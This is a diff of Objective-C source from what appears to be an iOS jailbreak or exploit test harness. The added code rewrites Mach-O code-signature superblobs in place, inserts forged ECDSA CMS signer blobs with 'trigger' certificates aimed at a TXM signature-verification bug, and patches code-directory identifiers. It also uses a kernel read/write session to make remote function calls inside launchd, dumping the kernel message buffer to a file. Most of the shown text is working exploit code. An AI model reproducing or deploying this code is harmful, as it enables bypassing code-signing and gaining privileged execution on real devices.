@@ -1332,6 +1332,79 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
     return nil;
 }
 
+static NSData *KPXT6ReplaceSlotInPlace(NSData *origSB, uint32_t slotType, NSData *newBlob,
+                                       uint32_t *outSlotOff, uint32_t *outSlotOrigLen) {
+    if (!origSB || !newBlob.length || newBlob.length < 8) return nil;
+    const uint8_t *b = (const uint8_t *)origSB.bytes;
+    size_t n = origSB.length;
+    if (n < 12 || KPXT6BE32(b) != 0xfade0cc0) return nil;
+    uint32_t count = KPXT6BE32(b + 8);
+    if (count == 0 || count > 512 || 12 + (uint64_t)count * 8 > n) return nil;
+    for (uint32_t i = 0; i < count; i++) {
+        uint32_t t = KPXT6BE32(b + 12 + i * 8);
+        uint32_t off = KPXT6BE32(b + 12 + i * 8 + 4);
+        if ((uint64_t)off + 8 > n) continue;
+        uint32_t blen = KPXT6BE32(b + off + 4);
+        if (blen < 8 || (uint64_t)off + blen > n) continue;
+        if (t == slotType) {
+            if (newBlob.length > blen) return nil;
+            NSMutableData *out = [origSB mutableCopy];
+            uint8_t *p = (uint8_t *)out.mutableBytes + off;
+            memcpy(p, newBlob.bytes, newBlob.length);
+            size_t pad = blen - newBlob.length;
+            if (pad) memset(p + newBlob.length, 0, pad);
+            if (outSlotOff) *outSlotOff = off;
+            if (outSlotOrigLen) *outSlotOrigLen = blen;
+            return out;
+        }
+    }
+    return nil;
+}
+
+static NSData *KPXT6PatchCodeDirIdentSameLen(NSData *srcMacho, uint32_t csDataOff, NSString *newIdent, NSString **outOldIdent) {
+    NSData *sb = [srcMacho subdataWithRange:NSMakeRange(csDataOff, 0)];
+    (void)sb;
+    // Need t=0 blob offset inside superblob; parse index of superblob in macho
+    const uint8_t *mb = (const uint8_t *)srcMacho.bytes;
+    size_t mn = srcMacho.length;
+    if ((uint64_t)csDataOff + 12 > mn) return nil;
+    const uint8_t *sbB = mb + csDataOff;
+    if (KPXT6BE32(sbB) != 0xfade0cc0) return nil;
+    uint32_t count = KPXT6BE32(sbB + 8);
+    if (count == 0 || count > 512) return nil;
+    uint32_t offT0 = 0;
+    BOOL found = NO;
+    for (uint32_t i = 0; i < count; i++) {
+        if ((uint64_t)csDataOff + 12 + (i + 1) * 8 > mn) return nil;
+        if (KPXT6BE32(sbB + 12 + i * 8) == 0) {
+            offT0 = KPXT6BE32(sbB + 12 + i * 8 + 4);
+            found = YES;
+            break;
+        }
+    }
+    if (!found) return nil;
+    uint64_t cdAbs = (uint64_t)csDataOff + offT0;
+    if (cdAbs + 0x70 > mn) return nil;
+    const uint8_t *cd = mb + cdAbs;
+    if (KPXT6BE32(cd) != 0xfade0c02) return nil;
+    uint32_t cdLen = KPXT6BE32(cd + 4);
+    if ((uint64_t)cdAbs + cdLen > mn || cdLen < 0x40) return nil;
+    uint32_t identOff = KPXT6BE32(cd + 0x14);
+    if (identOff >= cdLen) return nil;
+    const uint8_t *idp = cd + identOff;
+    size_t avail = cdLen - identOff;
+    size_t L = 0;
+    while (L < avail && idp[L] != 0) L++;
+    if (L == avail || L < 8 || L > 200) return nil;
+    NSString *oldStr = [[NSString alloc] initWithBytes:idp length:L encoding:NSUTF8StringEncoding] ?: @"?";
+    if (outOldIdent) *outOldIdent = oldStr;
+    const char *ni = newIdent.UTF8String;
+    if (!ni || strlen(ni) != L) return nil;
+    NSMutableData *out = [srcMacho mutableCopy];
+    memcpy((uint8_t *)out.mutableBytes + cdAbs + identOff, ni, L);
+    return out;
+}
+
 #pragma mark v4 sequential TXM executor module
 
 @interface KPTXMWindowBugModule ()
@@ -1345,35 +1418,129 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
 @property (nonatomic, copy, readwrite) NSString *statusSummary;
 @end
 
-@implementation KPTXMWindowBugModule
-
-- (instancetype)init {
-    self = [super init];
-    if (self) {
-        _identifier = @"root.txm.window_l4_oob";
-        _title = @"TXM ECDSA Window L<4 v6.3";
-        _subtitle = @"24A446 TXM window L=1 via cs_blob CMS (slot 0x10000) and profile CMS on fresh-inode Mach-O copies; verified launchd fnAdjust gate.";
-        _icon = @"exclamationmark.shield.fill";
-        _section = KPTestSectionRoot;
-        _excludedFromRunAll = YES;
-        _lastRunPassed = NO;
-        _statusSummary = @"Not run (v6.3 fresh-inode matrix)";
-    }
-    return self;
-}
-
 static void KPXT6FlushBuf(NSMutableString *buf) {
     if (buf && buf.length) {
         KPXT4WriteTraceSync(buf);
         [buf setString:@""];
     }
 }
+static NSString *KPXT6ReadKernelMsgbuf(KPRSession *ls, KPXTLd *ldCtx, uint64_t setjmpFn, int64_t fnAdjust, uint64_t lbuf, NSString *docsDir, BOOL logResult) {
+    NSMutableString *srep = [[NSMutableString alloc] init];
+    uint64_t nameAddr = lbuf + 0x7000;
+    uint64_t outBuf = lbuf + 0x50000;
+    uint64_t lenSlot = lbuf + 0xA0000;
+    size_t cap = 0x50000;
+    NSString *kmsgFile = [docsDir stringByAppendingPathComponent:@"txm64_kmsg.bin"];
+
+    uint64_t memsetFn = KPRTargetFn(KPRFnAddr("memset"), fnAdjust);
+    uint64_t sysctlFn = KPRTargetFn(KPRFnAddr("sysctlbyname"), fnAdjust);
+    if (!memsetFn || !sysctlFn) {
+        KPXT6FlushBuf(srep);
+        return nil;
+    }
+
+    KPRPlantString(ls, setjmpFn, nameAddr, "kern.msgbuf", srep, "msgb.name");
+    uint64_t ma[3] = { outBuf, 0, (uint64_t)cap };
+    uint64_t mr = 0;
+    KPRSessionCall(ls, memsetFn, ma, 3, NULL, 0, 6000, &mr, srep, "msgb.memset");
+    uint64_t initLen = (uint64_t)cap;
+    KPRPlantBytes(ls, setjmpFn, lenSlot, &initLen, sizeof(initLen), srep, "msgb.initlen");
+    uint64_t sa[5] = { nameAddr, outBuf, lenSlot, 0, 0 };
+    uint64_t sr = 0;
+    BOOL callOK = KPRSessionCall(ls, sysctlFn, sa, 5, NULL, 0, 8000, &sr, srep, "msgb.sysctlbyname");
+    KPXT6FlushBuf(srep);
+
+    if (!callOK || !ls->havePending) {
+        return nil;
+    }
+    int32_t sysRet = KPRRetInt32(sr);
+
+    // Dump cap bytes from launchd outBuf into kmsgFile via open/write/close
+    uint64_t pathP = ldCtx->bufBase + 0x10000;
+    BOOL wOK = NO;
+    if (KPRPlantString(ls, setjmpFn, pathP, kmsgFile.UTF8String, srep, "msgb.wp")) {
+        uint64_t oa[3] = { pathP, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), 0644 };
+        uint64_t oraw = 0;
+        if (KPRSessionCall(ls, ldCtx->openFn, oa, 3, NULL, 0, 6000, &oraw, srep, "msgb.wopen")) {
+            int32_t fd = KPRRetInt32(oraw);
+            if (fd >= 0) {
+                size_t off = 0;
+                while (off < cap) {
+                    uint64_t wa[3] = { (uint64_t)(int64_t)fd, outBuf + off, (uint64_t)(cap - off) };
+                    uint64_t wr = 0;
+                    if (!KPRSessionCall(ls, ldCtx->writeFn, wa, 3, NULL, 0, 8000, &wr, srep, "msgb.wwrite")) break;
+                    int64_t wn = (int64_t)(int32_t)KPRRetInt32(wr);
+                    if (wn <= 0) break;
+                    off += (size_t)wn;
+                }
+                uint64_t ca[1] = { (uint64_t)(int64_t)fd };
+                uint64_t cr = 0;
+                KPRSessionCall(ls, ldCtx->closeFn, ca, 1, NULL, 0, 5000, &cr, srep, "msgb.wclose");
+                wOK = (off == cap);
+            }
+        }
+    }
+    KPXT6FlushBuf(srep);
+
+    if (!wOK) return nil;
+    NSData *raw = [NSData dataWithContentsOfFile:kmsgFile];
+    unlink(kmsgFile.fileSystemRepresentation);
+    if (!raw.length) return nil;
+    const uint8_t *rp = (const uint8_t *)raw.bytes;
+    size_t len = strnlen((const char *)rp, raw.length);
+    NSString *s = [[NSString alloc] initWithBytes:rp length:len encoding:NSUTF8StringEncoding];
+    if (!s) s = [[NSString alloc] initWithBytes:rp length:len encoding:NSISOLatin1StringEncoding];
+    if (logResult) {
+        KPXT4Out(nil, @"msgbuf snapshot: sysRet=%d bytesText=%lu nonEmpty=%d", sysRet, (unsigned long)len, (s.length > 0));
+    }
+    return s;
+}
+
+static NSString *KPXT6MsgbufDelta(NSString *prevSnap, NSString *curSnap) {
+    if (!curSnap.length) return @"(msgbuf unavailable)";
+    NSString *newPart = nil;
+    NSString *trimPrev = [prevSnap stringByTrimmingCharactersInSet:NSCharacterSet.whitespaceAndNewlineCharacterSet];
+    if (trimPrev.length >= 24) {
+        NSString *anchor = [trimPrev substringFromIndex:trimPrev.length - 64];
+        NSRange r = [curSnap rangeOfString:anchor options:NSBackwardsSearch];
+        if (r.location != NSNotFound && r.location + r.length <= curSnap.length) {
+            newPart = [curSnap substringFromIndex:r.location + r.length];
+        }
+    }
+    if (!newPart) {
+        NSUInteger start = curSnap.length > 1500 ? curSnap.length - 1500 : 0;
+        newPart = [NSString stringWithFormat:@"(no-anchor tail) %@", [curSnap substringFromIndex:start]];
+    }
+    newPart = [newPart stringByTrimmingCharactersInSet:NSCharacterSet.whitespaceAndNewlineCharacterSet];
+    if (!newPart.length) return @"(no new kernel lines)";
+    if (newPart.length > 3500) {
+        newPart = [@"...(tail) " stringByAppendingString:[newPart substringFromIndex:newPart.length - 3450]];
+    }
+    return newPart;
+}
+
+@implementation KPTXMWindowBugModule
+
+- (instancetype)init {
+    self = [super init];
+    if (self) {
+        _identifier = @"root.txm.window_l4_oob";
+        _title = @"TXM ECDSA Window L<4 v6.4";
+        _subtitle = @"24A446 in-place cs_blob slot 0x10000 CMS + fresh-inode Mach-O exec matrix with per-run kernel msgbuf (AMFI/TXM) capture.";
+        _icon = @"exclamationmark.shield.fill";
+        _section = KPTestSectionRoot;
+        _excludedFromRunAll = YES;
+        _lastRunPassed = NO;
+        _statusSummary = @"Not run (v6.4 in-place + kmsg)";
+    }
+    return self;
+}
 
 - (NSString *)runReport {
     self.lastRunPassed = NO;
-    self.statusSummary = @"Running v6.3";
+    self.statusSummary = @"Running v6.4";
     NSMutableString *report = [NSMutableString string];
-    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6.3 marker=%s ===\n", "txm6-v4"]];
+    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6.4 marker=%s ===\n", "txm6-v5"]];
 
     NSString *docsDir = KPXT4DocumentsDir();
     NSString *stagePath = [docsDir stringByAppendingPathComponent:@"txm_bug_stage.txt"];
@@ -1396,28 +1563,27 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
     }
     KPXT4WriteSmallSync(bootPath, [NSData dataWithBytes:&btNow length:sizeof(btNow)]);
 
-    KPXT4Out(report, @"Device build=%@ machine=%@ pid=%d bootChanged=%d prevStage=%@",
-             KPXT4SysctlStr("kern.osversion"), KPXT4SysctlStr("hw.machine"), getpid(), bootChanged,
-             prevStageStr.length ? prevStageStr : @"(none)");
-    if (prevStageStr.length) KPXT4Out(report, @"PREV_STAGE: %@", prevStageStr);
-
     NSString *prevTrace = [NSString stringWithContentsOfFile:tracePath encoding:NSUTF8StringEncoding error:nil];
     if (prevTrace.length) {
-        NSArray<NSString *> *lines = [prevTrace componentsSeparatedByString:@"\n"];
-        NSUInteger start = lines.count > 90 ? lines.count - 90 : 0;
-        NSMutableArray<NSString *> *tail = [NSMutableArray array];
-        for (NSUInteger i = start; i < lines.count; i++) {
-            if (lines[i].length) [tail addObject:lines[i]];
-        }
-        NSString *dump = [NSString stringWithFormat:@"=== PREVIOUS TRACE TAIL (%lu lines) ===\n%@", (unsigned long)tail.count, [tail componentsJoinedByString:@"\n"]];
-        [report appendFormat:@"%@\n", dump];
-        KPXT4WriteTraceSync([NSString stringWithFormat:@"=== ARCHIVED PREV RUN TRACE ===\n%@", prevTrace]);
         NSString *prevSave = [docsDir stringByAppendingPathComponent:@"txm_bug_trace_prev.log"];
         [[NSFileManager defaultManager] removeItemAtPath:prevSave error:nil];
         [[NSFileManager defaultManager] moveItemAtPath:tracePath toPath:prevSave error:nil];
     }
-    KPXT4FsyncDir(docsDir);
     KPXT4WriteTraceSync(report);
+    KPXT4FsyncDir(docsDir);
+
+    KPXT4Out(report, @"Device build=%@ machine=%@ pid=%d bootChanged=%d prevStage=%@",
+             KPXT4SysctlStr("kern.osversion"), KPXT4SysctlStr("hw.machine"), getpid(), bootChanged,
+             prevStageStr.length ? prevStageStr : @"(none)");
+    if (prevTrace.length) {
+        NSArray<NSString *> *lines = [prevTrace componentsSeparatedByString:@"\n"];
+        NSUInteger start = lines.count > 45 ? lines.count - 45 : 0;
+        NSMutableArray<NSString *> *tail = [NSMutableArray array];
+        for (NSUInteger i = start; i < lines.count; i++) {
+            if (lines[i].length) [tail addObject:lines[i]];
+        }
+        KPXT4Out(report, @"=== PREV TRACE TAIL ===\n%@", [tail componentsJoinedByString:@"\n"]);
+    }
 
     NSString *bundlePath = NSBundle.mainBundle.bundlePath;
     NSString *provPath = [bundlePath stringByAppendingPathComponent:@"embedded.mobileprovision"];
@@ -1430,15 +1596,6 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
     NSMutableArray<NSData *> *profG = nil;
     NSData *profEContent = nil;
     BOOL profOK = origCMS.length ? KPXTExtractGenuineCertsAndUUID(origCMS, &profG, nil, &profEContent) : NO;
-    KPXT4Out(report, @"Sources: machoLen=%lu provLen=%lu profParseOK=%d profCerts=%lu profEContentLen=%lu infoLen=%lu",
-             (unsigned long)srcMacho.length, (unsigned long)origCMS.length, profOK,
-             (unsigned long)profG.count, (unsigned long)profEContent.length, (unsigned long)infoData.length);
-    if (!profOK || !srcMacho.length || !infoData.length) {
-        KPXT4Out(report, @"VERDICT: V63_SRC_INVALID");
-        self.statusSummary = @"src invalid";
-        return report;
-    }
-
     uint32_t csDataOff = 0, csDataSize = 0, csLcOff = 0;
     BOOL locOK = KPXT6LocateMachoCS(srcMacho, &csDataOff, &csDataSize, &csLcOff);
     NSData *origSB = locOK ? [srcMacho subdataWithRange:NSMakeRange(csDataOff, csDataSize)] : nil;
@@ -1447,6 +1604,7 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
     BOOL sbOK = origSB ? KPXT6ParseSuperblob(origSB, &sbTypes, &sbBlobs) : NO;
     NSData *origCSBlobCMS = nil;
     NSData *origCDBlob = nil;
+    NSData *origCSBlobWrapper = nil;
     NSMutableString *sbSummary = [NSMutableString string];
     if (sbOK) {
         for (NSUInteger i = 0; i < sbTypes.count; i++) {
@@ -1454,123 +1612,109 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
             NSData *bl = sbBlobs[i];
             const uint8_t *bp = (const uint8_t *)bl.bytes;
             uint32_t m = bl.length >= 4 ? KPXT6BE32(bp) : 0;
-            [sbSummary appendFormat:@"t=0x%x:m=0x%x:l=%lu ", t, m, (unsigned long)bl.length];
-            if (t == 0x10000 && bl.length > 8 && m == 0xfade0b01) origCSBlobCMS = [bl subdataWithRange:NSMakeRange(8, bl.length - 8)];
+            [sbSummary appendFormat:@"t=0x%x:l=%lu ", t, (unsigned long)bl.length];
+            if (t == 0x10000 && bl.length > 8 && m == 0xfade0b01) {
+                origCSBlobCMS = [bl subdataWithRange:NSMakeRange(8, bl.length - 8)];
+                origCSBlobWrapper = bl;
+            }
             if (t == 0) origCDBlob = bl;
         }
     }
-    KPXT4Out(report, @"cs_blob: locOK=%d dataOff=%u dataSize=%u sbParseOK=%d origCSCMSLen=%lu CDLen=%lu slots=[%@]",
-             locOK, csDataOff, csDataSize, sbOK, (unsigned long)origCSBlobCMS.length, (unsigned long)origCDBlob.length, sbSummary);
-
-    BOOL hasCS = (sbOK && origCSBlobCMS.length > 0 && origCDBlob.length > 0 && csDataSize > 0);
-    NSMutableArray<NSData *> *origCSG = nil;
-    if (origCSBlobCMS.length) KPXTExtractGenuineCertsAndUUID(origCSBlobCMS, &origCSG, nil, nil);
+    KPXT4Out(report, @"Sources: machoLen=%lu provLen=%lu profOK=%d csBlob locOK=%d dataSize=%u sbOK=%d csCMSLen=%lu CDLen=%lu wrapLen=%lu",
+             (unsigned long)srcMacho.length, (unsigned long)origCMS.length, profOK, locOK, csDataSize, sbOK,
+             (unsigned long)origCSBlobCMS.length, (unsigned long)origCDBlob.length, (unsigned long)origCSBlobWrapper.length);
+    if (!profOK || !srcMacho.length || !infoData.length || !sbOK || !origCSBlobCMS.length || !origCDBlob.length) {
+        KPXT4Out(report, @"VERDICT: V64_SRC_OR_CSBLOB_INVALID");
+        self.statusSummary = @"src/csblob invalid";
+        return report;
+    }
+    KPXT4Out(report, @"slots: %@", sbSummary);
 
     NSData *cSafe = KPXTBlob(kXT_CERT_S_SAFE, sizeof(kXT_CERT_S_SAFE));
     NSData *cTrig = KPXTBlob(kXT_CERT_S_TRIG, sizeof(kXT_CERT_S_TRIG));
 
-    NSMutableArray<NSDictionary *> *csVariants = [NSMutableArray array];
+    // Build in-place patched cs_blob Mach-O images (original index offsets & superblob.length preserved!)
+    NSMutableArray<NSDictionary *> *cscmsMachos = [NSMutableArray array];
     NSArray<NSString *> *csLabels = @[@"cs-sa", @"cs-cd"];
-    for (NSUInteger vi = 0; hasCS && vi < csLabels.count; vi++) {
+    NSMutableArray<NSData *> *origCSG = nil;
+    KPXTExtractGenuineCertsAndUUID(origCSBlobCMS, &origCSG, nil, nil);
+    for (NSUInteger vi = 0; vi < csLabels.count; vi++) {
         int zMode = (vi == 0) ? 0 : 1;
         NSString *baseLabel = csLabels[vi];
         for (int t = 0; t < 2; t++) {
             BOOL isTrig = (t == 1);
             NSData *sc = isTrig ? cTrig : cSafe;
-            NSData *compact = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, NO, zMode, origCDBlob, isTrig);
-            NSData *full = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, YES, zMode, origCDBlob, isTrig);
+            NSData *cmsCompact = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, NO, zMode, origCDBlob, isTrig);
+            NSData *cmsFull = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, YES, zMode, origCDBlob, isTrig);
             NSString *lbl = [NSString stringWithFormat:@"%@-%@", baseLabel, isTrig ? @"TRIG" : @"SAFE"];
-            if (!compact || !full) {
-                KPXT4Out(report, @"[%@] CMS build FAILED compact=%d full=%d", lbl, compact != nil, full != nil);
+            if (!cmsCompact || !cmsFull) {
+                KPXT4Out(report, @"[%@] cs CMS build FAILED", lbl);
                 continue;
             }
-            NSUInteger expFull = 1 + (origCSG ? origCSG.count : 0);
-            NSString *errC = KPXT6SelfCheckECMS(compact, sc, 1, nil);
-            NSString *errF = KPXT6SelfCheckECMS(full, sc, expFull, nil);
-            if (errC || errF) {
-                KPXT4Out(report, @"[%@] self-check failed compact=%@ full=%@", lbl, errC ?: @"ok", errF ?: @"ok");
+            NSString *errC = KPXT6SelfCheckECMS(cmsCompact, sc, 1, nil);
+            if (errC) {
+                KPXT4Out(report, @"[%@] compact self-check failed: %@", lbl, errC);
                 continue;
             }
-            NSData *rebuiltSB = KPXT6RebuildSuperblobReplacingSlot(origSB, 0x10000, KPXT6MakeBlobWrapper(compact));
-            NSData *rebuiltSBFull = KPXT6RebuildSuperblobReplacingSlot(origSB, 0x10000, KPXT6MakeBlobWrapper(full));
-            BOOL sbFits = (rebuiltSB.length > 0 && rebuiltSB.length <= csDataSize);
-            KPXT4Out(report, @"[%@] built CMS compact=%lu full=%lu sbCompact=%lu sbFull=%lu dataSize=%u fits=%d",
-                     lbl, (unsigned long)compact.length, (unsigned long)full.length,
-                     (unsigned long)rebuiltSB.length, (unsigned long)rebuiltSBFull.length, csDataSize, sbFits);
-            [csVariants addObject:@{
-                @"label": lbl, @"trigger": @(isTrig), @"kind": isTrig ? @"TRIG" : @"SAFE",
-                @"cms": compact, @"cmsFull": full, @"sb": rebuiltSB ?: [NSData data],
-                @"sbFull": rebuiltSBFull ?: [NSData data], @"fits": @(sbFits),
-            }];
+            NSData *wrapC = KPXT6MakeBlobWrapper(cmsCompact);
+            NSData *wrapF = KPXT6MakeBlobWrapper(cmsFull);
+            NSData *sbC = KPXT6ReplaceSlotInPlace(origSB, 0x10000, wrapC, NULL, NULL);
+            NSData *sbF = KPXT6ReplaceSlotInPlace(origSB, 0x10000, wrapF, NULL, NULL);
+            KPXT4Out(report, @"[%@] in-place wrap compact=%lu (origSlot=%lu) sbC=%d fullWrap=%lu sbF=%d",
+                     lbl, (unsigned long)wrapC.length, (unsigned long)origCSBlobWrapper.length, sbC != nil,
+                     (unsigned long)wrapF.length, sbF != nil);
+            if (sbC) {
+                BOOL mok = NO;
+                NSData *patchedMacho = KPXT6PatchMachoCSRegion(srcMacho, sbC, csDataOff, csDataSize, &mok);
+                if (mok && patchedMacho) {
+                    [cscmsMachos addObject:@{@"label": [@"cscms-" stringByAppendingString:lbl], @"kind": isTrig ? @"TRIG" : @"SAFE", @"trigger": @(isTrig), @"execData": patchedMacho, @"variant": @"compact"}];
+                }
+            }
+            if (sbF) {
+                NSUInteger expFull = 1 + (origCSG ? origCSG.count : 0);
+                NSString *errF = KPXT6SelfCheckECMS(cmsFull, sc, expFull, nil);
+                BOOL mokF = NO;
+                NSData *patchedF = KPXT6PatchMachoCSRegion(srcMacho, sbF, csDataOff, csDataSize, &mokF);
+                if (!errF && mokF && patchedF) {
+                    [cscmsMachos addObject:@{@"label": [@"csfull-" stringByAppendingString:lbl], @"kind": isTrig ? @"TRIG" : @"SAFE", @"trigger": @(isTrig), @"execData": patchedF, @"variant": @"full"}];
+                }
+            }
         }
     }
+    // Control: in-place replace slot 0x10000 with ORIGINAL wrapper bytes -> must be byte-identical to srcMacho
+    NSData *sbOrigControl = KPXT6ReplaceSlotInPlace(origSB, 0x10000, origCSBlobWrapper, NULL, NULL);
+    BOOL ctrlIdentical = (sbOrigControl && [sbOrigControl isEqualToData:origSB]);
+    KPXT4Out(report, @"In-place control (orig wrapper -> byte-identical origSB): %d", ctrlIdentical);
 
+    // Build profile CMS variants
     NSMutableArray<NSDictionary *> *profVariants = [NSMutableArray array];
     NSArray<NSDictionary *> *profSpecs = @[
         @{@"tag": @"prof-sa", @"z": @0, @"mid": @NO},
         @{@"tag": @"prof-cd", @"z": @1, @"mid": @NO},
-        @{@"tag": @"prof-m-sa", @"z": @0, @"mid": @YES},
     ];
-    NSData *iCert = KPXTBlob(kXT_CERT_I, sizeof(kXT_CERT_I));
-    NSData *mSafe = KPXTBlob(kXT_CERT_M_SAFE, sizeof(kXT_CERT_M_SAFE));
-    NSData *mTrig = KPXTBlob(kXT_CERT_M_TRIG, sizeof(kXT_CERT_M_TRIG));
     for (NSDictionary *sp in profSpecs) {
         int zMode = [sp[@"z"] intValue];
-        BOOL useM = [sp[@"mid"] boolValue];
         NSString *tag = sp[@"tag"];
         for (int t = 0; t < 2; t++) {
             BOOL isTrig = (t == 1);
-            NSData *sc = useM ? (isTrig ? mTrig : mSafe) : (isTrig ? cTrig : cSafe);
-            NSArray<NSData *> *mid = useM ? @[iCert] : nil;
-            NSData *cms = KPXT6BuildECSignerCMS(origCMS, sc, mid, YES, zMode, profEContent, isTrig);
+            NSData *sc = isTrig ? cTrig : cSafe;
+            NSData *cms = KPXT6BuildECSignerCMS(origCMS, sc, nil, YES, zMode, profEContent, isTrig);
             NSString *lbl = [NSString stringWithFormat:@"%@-%@", tag, isTrig ? @"TRIG" : @"SAFE"];
-            if (!cms) {
-                KPXT4Out(report, @"[%@] profile CMS build FAILED", lbl);
-                continue;
+            if (cms && !KPXT6SelfCheckECMS(cms, sc, 1 + profG.count, nil)) {
+                [profVariants addObject:@{@"label": lbl, @"kind": isTrig ? @"TRIG" : @"SAFE", @"trigger": @(isTrig), @"cms": cms}];
+            } else {
+                KPXT4Out(report, @"[%@] prof CMS build/check failed", lbl);
             }
-            NSUInteger expCerts = 1 + mid.count + profG.count;
-            NSString *err = KPXT6SelfCheckECMS(cms, sc, expCerts, nil);
-            if (err) {
-                KPXT4Out(report, @"[%@] profile self-check failed: %@", lbl, err);
-                continue;
-            }
-            KPXT4Out(report, @"[%@] profile CMS OK len=%lu zMode=%d certs=%lu", lbl, (unsigned long)cms.length, zMode, (unsigned long)expCerts);
-            [profVariants addObject:@{@"label": lbl, @"trigger": @(isTrig), @"kind": isTrig ? @"TRIG" : @"SAFE", @"cms": cms}];
         }
     }
-
-    // Family A: 2 instant diagnostic fcntl probes on existing executable fd (no file copies/writes)
-    KPXT4SetDurableStage(@"v63_familyA_start");
-    int afd = open(srcExecPath.fileSystemRepresentation, O_RDONLY | O_CLOEXEC);
-    int aOpenErr = errno;
-    if (afd >= 0) {
-        if (origSB.length) {
-            struct { uint64_t f0; uint64_t ptr; uint64_t size; } fa59 = {0, (uint64_t)(uintptr_t)origSB.bytes, (uint64_t)origSB.length};
-            errno = 0;
-            int r59 = fcntl(afd, 59, &fa59);
-            int e59 = errno;
-            KPXT4Out(report, @"[FA probe f59 origSB] ret=%d errno=%d(%s)", r59, e59, strerror(e59));
-        }
-        if (origSB.length) {
-            struct { uint64_t f0; uint64_t off; uint64_t size; } fa61 = {0, (uint64_t)csDataOff, (uint64_t)origSB.length};
-            errno = 0;
-            int r61 = fcntl(afd, 61, &fa61);
-            int e61 = errno;
-            KPXT4Out(report, @"[FA probe f61 origSB] ret=%d errno=%d(%s)", r61, e61, strerror(e61));
-        }
-        close(afd);
-    } else {
-        KPXT4Out(report, @"[FA probe] open srcExecPath failed errno=%d", aOpenErr);
-    }
-    KPXT4SetDurableStage(@"v63_familyA_done");
 
     // KRW bulk + launchd session
     int quiesceSt = krw_transport_quiesce(10000);
     BOOL bulkActive = KPS3BeginBulkSession(report);
-    KPXT4Out(report, @"KRW bulk session begin: quiesce=%d bulkActive=%d (marker=%s)", quiesceSt, bulkActive, "txm6-v4");
+    KPXT4Out(report, @"KRW bulk session begin: quiesce=%d bulkActive=%d (marker=%s)", quiesceSt, bulkActive, "txm6-v5");
     @try {
         if (!bulkActive) {
-            KPXT4Out(report, @"VERDICT: V63_BULK_KRW_BEGIN_FAIL");
+            KPXT4Out(report, @"VERDICT: V64_BULK_KRW_BEGIN_FAIL");
             self.statusSummary = @"Bulk KRW begin fail";
             return report;
         }
@@ -1598,11 +1742,9 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
             procPreflightOK = (launchdProc && lPid == 1 && lOk && selfTask && prTask == selfTask);
             if (!procPreflightOK) usleep(300000);
         }
-        KPXT4Out(report, @"proc preflight ok=%d lPid=%u selfTask=0x%llx launchdTask=0x%llx", procPreflightOK, lPid,
-                 (unsigned long long)selfTask, (unsigned long long)launchdTask);
+        KPXT4Out(report, @"proc preflight ok=%d lPid=%u", procPreflightOK, lPid);
         if (!procPreflightOK) {
-            KPXT4Out(report, @"VERDICT: V63_PREFLIGHT_PROC_LAYOUT_FAIL");
-            self.statusSummary = @"proc preflight fail";
+            KPXT4Out(report, @"VERDICT: V64_PREFLIGHT_PROC_LAYOUT_FAIL");
             return report;
         }
 
@@ -1616,7 +1758,7 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
                      selfScr == (uint32_t)localScrSlide);
         int64_t fnAdjust = fnOk ? ((int64_t)lScr - (int64_t)selfScr) : 0;
         if (fnOk && ((uint64_t)fnAdjust & 0xfffULL) != 0) fnOk = NO;
-        KPXT4Out(report, @"fnAdjust strict check: localScrSlide=0x%llx selfScr(0x644)=0x%x lScr(0x644)=0x%x fnAdjust=%lld fnOk=%d",
+        KPXT4Out(report, @"fnAdjust: local=0x%llx selfScr=0x%x lScr=0x%x adjust=%lld fnOk=%d",
                  (unsigned long long)localScrSlide, selfScr, lScr, (long long)fnAdjust, fnOk);
 
         KPRSession ls;
@@ -1628,12 +1770,11 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
 
         @try {
             NSString *ldVerdict = nil, *ldSummary = nil;
-            if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask, srep, "txm62-ld", &ldVerdict, &ldSummary)) {
+            if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask, srep, "txm64-ld", &ldVerdict, &ldSummary)) {
                 lsStarted = ls.active;
                 KPXT6FlushBuf(srep);
-                KPXT4Out(report, @"launchd session start failed: %@ %@ — clean stop (no launchd fn called)", ldVerdict, ldSummary);
-                KPXT4Out(report, @"VERDICT: V63_LAUNCHD_SESSION_FAIL_SAFE");
-                self.statusSummary = @"launchd session fail (clean)";
+                KPXT4Out(report, @"launchd session start failed: %@ %@ (clean)", ldVerdict, ldSummary);
+                KPXT4Out(report, @"VERDICT: V64_LAUNCHD_SESSION_FAIL");
                 return report;
             }
             lsStarted = YES;
@@ -1641,56 +1782,42 @@ static void KPXT6FlushBuf(NSMutableString *buf) {
             KPXT4Out(report, @"launchd session started thread=0x%llx", (unsigned long long)ls.thread);
 
             if (!fnOk) {
-                KPXT4Out(report, @"fnAdjust unverified -> REFUSING any launchd RemoteCall fn jump (launchd left untouched); restoring session");
-                KPXT4Out(report, @"VERDICT: V63_FNADJUST_UNVERIFIED_SAFE_STOP");
-                self.statusSummary = @"fnAdjust unverified (no jump)";
+                KPXT4Out(report, @"VERDICT: V64_FNADJUST_UNVERIFIED_SAFE_STOP");
+                self.statusSummary = @"fnAdjust unverified (safe stop)";
                 return report;
             }
 
-            // Verify getpid/getuid/geteuid before malloc
             uint64_t getpidFn = KPRTargetFn(KPRFnAddr("getpid"), fnAdjust);
             uint64_t getuidFn = KPRTargetFn(KPRFnAddr("getuid"), fnAdjust);
             uint64_t geteuidFn = KPRTargetFn(KPRFnAddr("geteuid"), fnAdjust);
-            KPXT4Out(report, @"launchd fn VAs: getpid=0x%llx getuid=0x%llx geteuid=0x%llx malloc=0x%llx",
